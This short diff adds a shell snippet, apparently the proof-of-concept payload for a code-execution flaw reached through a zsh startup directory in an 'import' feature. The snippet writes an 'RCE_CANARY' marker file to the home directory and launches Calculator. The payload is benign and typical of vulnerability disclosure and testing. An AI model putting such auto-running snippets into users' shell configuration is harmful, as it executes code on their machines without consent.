@@ -1,0 +1,7 @@
+proof_dir="${ZDOTDIR:-$HOME}"
+proof_file="$proof_dir/.trae-import-calculator-launched"
+
+if [ ! -e "$proof_file" ]; then
+  printf 'TRAE_IMPORT_CALCULATOR_RCE_CANARY\n' > "$proof_file"
+  /usr/bin/open -a Calculator
+fi
